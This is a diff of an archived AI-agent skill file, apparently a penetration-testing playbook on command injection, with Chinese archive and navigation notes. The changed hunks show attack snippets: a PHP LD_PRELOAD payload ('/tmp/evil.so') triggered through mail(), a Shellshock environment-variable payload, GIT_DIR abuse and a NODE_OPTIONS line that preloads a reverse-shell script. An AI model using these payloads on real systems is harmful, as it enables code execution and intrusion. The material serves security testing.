@@ -1,10 +1,15 @@
 <!-- archived from /root/.hermes/skills/security/cmdi-command-injection/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/cmdi-command-injection/SKILL.md on 2026-10-21 -->
+
 ---
 name: cmdi-command-injection
 description: >-
   Command injection playbook. Use when user input may reach shell commands, process execution, converters, import pipelines, or blind out-of-band command sinks.
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/cmdi-command-injection`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/cmdi-command-injection/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/cmdi-command-injection`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/cmdi-command-injection/…')`，不要相对 `references/legacy/` 解析。
 
@@ -387,7 +392,7 @@ When `system()`, `exec()`, `shell_exec()`, `passthru()`, `popen()`, `proc_open()
 // 2. Set LD_PRELOAD to point to it
 putenv("LD_PRELOAD=/tmp/evil.so");
 // 3. Trigger external process (mail() calls sendmail)
-mail("<EMAIL-REDACTED>", "", "");
+mail("a@b.com", "", "");
 // The .so's constructor runs with shell access
 ```
 
@@ -396,7 +401,7 @@ mail("<EMAIL-REDACTED>", "", "");
 ```php
 // If bash is vulnerable to Shellshock:
 putenv("PHP_LOL=() { :; }; /usr/bin/id > /tmp/out");
-mail("<EMAIL-REDACTED>", "", "");
+mail("a@b.com", "", "");
 // Bash processes the function definition and runs the trailing command
 ```
 
@@ -673,7 +678,7 @@ When an application allows setting or influencing environment variables, several
 ```php
 // When putenv() is not disabled and mail() is available:
 putenv("LD_PRELOAD=/tmp/evil.so");
-mail("<EMAIL-REDACTED>","","","");
+mail("a@b.com","","","");
 // mail() invokes sendmail → loads evil.so → constructor executes arbitrary code
 ```
 
@@ -689,3 +694,14 @@ GIT_DIR=/tmp/evil_repo/.git git status
 NODE_OPTIONS="--require=/tmp/reverse_shell.js" node /app/server.js
 # reverse_shell.js is loaded before server.js
 ```
+
+## 壳层新增（2026-11-21 同步）
+
+## 全文导航（已拆分）
+主卡保留前 10 节；其余 5 节在 `references/full.md`：
+- 10. PHP disable_functions BYPASS PATHS
+- 11. COMPONENT-LEVEL COMMAND INJECTION
+- 12. WINDOWS CMD.EXE VS POWERSHELL INJECTION MATRIX
+- 13. CONTAINER / K8S EXEC INJECTION
+- 14. ENVIRONMENT VARIABLE INJECTION
+加载：`skill_view(name='cmdi-command-injection', file_path='references/full.md')`
